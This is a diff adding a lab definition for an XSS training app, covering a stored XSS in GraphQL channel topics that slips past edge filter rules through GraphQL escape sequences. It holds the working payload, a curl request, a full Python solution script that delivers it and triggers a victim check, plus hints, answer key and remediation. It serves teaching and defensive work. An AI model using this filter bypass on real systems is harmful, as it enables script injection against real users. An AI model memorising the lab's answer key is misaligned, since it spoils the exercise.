@@ -1,0 +1,237 @@
+id: graphql-string-escape-edge
+order: 74
+title: GraphQL string escapes behind the edge rules
+category: graphql-api
+technique: filter-bypass
+api: graphql
+api_entry:
+  type: GraphQL API
+  endpoint: /graphql
+  docs: introspection
+difficulty: very-hard
+summary: Channel topics allow basic formatting. Edge rules in front of the GraphQL endpoint keep markup out of topic changes.
+description: |
+  Every channel has a **topic** (up to 60 characters, basic formatting) shown on the **Channels** page. Members set
+  topics through the GraphQL API. Because topics are shown as they are stored, edge rules in front of the endpoint
+  inspect every topic change first and refuse markup, wherever in the request it appears.
+
+  Make script run when **Priya Shah** opens **Channels** (`/channels`).
+application:
+  feature: Channels
+  route: /channels
+  method: GraphQL mutation setChannelTopic (edge rules, then GraphQL) → GET /channels
+vulnerable_input:
+  source: GraphQL mutation setChannelTopic, argument written as a string literal in the query
+  name: topic (GraphQL escape sequences)
+output_context: HTML element content (server-rendered list item)
+sink: channels.ejs — <div class="channel-topic"><%- c.topicHtml %></div> from channelTopicHtml() in src/routes/channels.js
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-172
+    name: Encoding Error
+  - id: CWE-436
+    name: Interpretation Conflict
+learning_objectives:
+- Tell a filter that reads the HTTP body from the parser that reads the query.
+- Use the escape sequences of the GraphQL language to change what a filter sees.
+- Recognise layered defences that all rely on one check.
+prerequisites:
+- Completed "A custom scalar checked only in literals".
+- Completed "UTF-16 past the helpdesk sync's edge rules".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views Channels.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/channels$
+  victim_steps:
+  - login: victim
+  - goto: /channels
+  - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset graphql-string-escape-edge). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "graphql-string-escape-edge", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/graphql/workspace.js
+  - services/app/src/routes/channels.js
+  region: lab:graphql-string-escape-edge
+  vulnerable: The edge rules read the request as JSON and inspect the query text and the variable values. A string literal in the query still holds GraphQL escapes, which only the GraphQL parser decodes. The Channels page prints the topic as stored.
+  secure: The edge rules also inspect every string literal as GraphQL decodes it, and the page sanitises the topic with the rich-text policy.
+  secure_reference: services/app/src/graphql/workspace.js and services/app/src/routes/channels.js (#region lab:graphql-string-escape-edge, secure branches)
+  data_flow:
+  - 'Source: POST /graphql {"query": "mutation { setChannelTopic(channel: …, topic: \"<GraphQL escapes>\") { topic } }"}'
+  - 'Filter: graphqlEdge() runs the markup rules over the query text and the variables — the text holds a backslash, "u003c" and "u006fnerror", none of which is a tag or an event handler'
+  - 'Decoding: the GraphQL parser turns the escapes into < and o: the topic is <img src=x onerror=…>'
+  - 'Storage: channels.topic'
+  - 'Sink: /channels prints the topic raw'
+  root_cause: |
+    The filter and the GraphQL parser read different representations of the same value. JSON decoding is not the
+    last decoding: GraphQL string literals have escapes of their own.
+  remediation: |
+    Inspect values after the last decoding (in the resolver, or by parsing the document the way the server will),
+    and encode or sanitise at output; a filter in front of an API is not output encoding.
+hints:
+- 'The blocked answer comes before GraphQL runs. What does the edge look at: the bytes, the JSON, or the GraphQL?'
+- Variables and the query text are both inspected. A value can also be written inside the query, in GraphQL syntax.
+- GraphQL string literals have escape sequences of their own, decoded by the GraphQL parser.
+solution:
+  payload: 'topic: "\u003cimg src=x \u006fnerror=alert(document.domain)\u003e" written in the query'
+  walkthrough: |
+    1. (Requests below use an API key from **Developers** as `$KEY`; the GraphQL explorer at `/graphql` works too.) `setChannelTopic(channel: "carrier-ops", topic: "Escalations")` works. `<b>` in the topic, inline or
+       in a variable, answers `403` with `REQUEST_BLOCKED` and a reference: the edge refused it before GraphQL ran.
+    2. The edge reads the JSON body. A literal written in the query text is still GraphQL syntax, with GraphQL's own
+       escapes: `\u003c` is `<`, `\u006f` is `o`. The edge sees a backslash; the GraphQL parser sees markup:
+       `request.json`:
+       ```json
+       {
+        "query": "mutation { setChannelTopic(channel: \"carrier-ops\", topic: \"\\u003cimg src=x \\u006fnerror=alert(document.domain)\\u003e\") { topic } }"
+       }
+       ```
+       ```
+       curl -X POST http://localhost:8280/graphql -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" --data @request.json
+       ```
+       → `200` and the topic `<img src=x onerror=alert(document.domain)>`.
+    3. Run the victim simulation: Priya's Channels page prints the topic and the dialog opens.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """GraphQL string escapes behind the edge rules: solution script.
+
+    Edge rules read channel-topic requests as JSON: the query text and the variable values. A string literal inside the
+    query keeps GraphQL's own escapes (\\u003c), which only the GraphQL parser decodes, after the edge looked."""
+    LAB = 'graphql-string-escape-edge'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+
+    def gql(session, query, variables=None):
+        """POST one GraphQL request; returns the JSON answer ({data, errors})."""
+        body = {'query': query, **({'variables': variables} if variables else {})}
+        return session.json('POST', '/graphql', body)[2]
+
+
+    def fields_of(session, type_name):
+        """Introspection: the fields (or input fields) of a type, with descriptions."""
+        t = gql(session, '{ __type(name: "%s") { fields { name description } inputFields { name description } } }' % type_name)['data']['__type']
+        return {f['name']: f['description'] for f in (t['fields'] or t['inputFields'] or [])}
+
+    MUTATION = 'mutation { setChannelTopic(channel: "carrier-ops", topic: "%s") { topic } }'
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. Markup in a topic is blocked by the edge, inline or in variables (403 REQUEST_BLOCKED).')
+    status, _, body = alex.json('POST', '/graphql', {'query': MUTATION % '<b>Escalations</b>'})
+    print('   inline:', status, body['errors'][0]['extensions']['code'])
+    status, _, body = alex.json('POST', '/graphql', {'query': 'mutation T($t: String!) { setChannelTopic(channel: "carrier-ops", topic: $t) { topic } }',
+                                                    'variables': {'t': '<b>Escalations</b>'}})
+    print('   variables:', status, body['errors'][0]['extensions']['code'])
+    status, _, body = alex.json('POST', '/graphql', {'query': MUTATION % 'Escalations'})
+    print('   plain:', status, body['data'])
+
+    step('2. GraphQL escapes in the literal: \\u003c is <, \\u006f is o. The edge sees backslashes, GraphQL decodes them.')
+    literal = r'\u003cimg src=x \u006fnerror=alert(document.domain)\u003e'
+    status, _, body = alex.json('POST', '/graphql', {'query': MUTATION % literal})
+    print('  ', status, body['data']['setChannelTopic']['topic'])
+
+    step('3. Priya opens Channels.')
+    hits = run_victim()
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /channels
+  - api:
+      method: POST
+      path: /graphql
+      json:
+        query: 'mutation { setChannelTopic(channel: "carrier-ops", topic: "\u003cimg src=x \u006fnerror=alert(document.domain)\u003e") { topic } }'
